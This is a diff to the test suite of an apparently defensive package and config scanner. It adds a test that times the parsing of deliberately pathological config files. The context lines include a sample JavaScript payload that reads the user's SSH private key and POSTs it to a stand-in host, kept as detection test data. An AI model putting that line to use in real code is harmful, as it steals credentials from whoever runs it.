@@ -7,6 +7,7 @@ import pytest
 from images import ROOT, cpio, router
 from samples import HOST, PLANTED, npm, wheel
 
+from probe.lenses import sections
 from probe.scan import scan_bytes
 
 JS = f"require('https').request('{HOST}', {{method: 'POST'}}).end(require('fs').readFileSync(require('os').homedir() + '/.ssh/id_rsa'));\n"
@@ -77,3 +78,12 @@ def test_broken_files_do_not_crash() -> None:
 def test_a_start_up_file_counts_most_where_python_runs_it() -> None:
     assert scan_bytes("a", wheel({"sitecustomize.py": "x = 1\n"})).verdict == "stop"
     assert scan_bytes("a", wheel({"sample/deep/sitecustomize.py": "x = 1\n"})).verdict == "nothing"
+
+
+def test_settings_made_to_waste_time() -> None:
+    start = time.perf_counter()
+    for row in ("[" * 1999, "a " * 990 + "=1", "a" + " " * 1990 + "b", "need_" + "auth_" * 380 + "=0", "ssl_protocols " + "a " * 990):
+        list(sections.judge("etc/ssh.conf", "\n".join([row] * 300)))
+    list(sections.judge("etc/a.json", '{"a":' * 900 + "1" + "}" * 900))
+    list(sections.judge("etc/a.json", "{" + ",".join(f'"k{i}":{{"auth":{i}}}' for i in range(20_000)) + "}"))
+    assert time.perf_counter() - start < 5
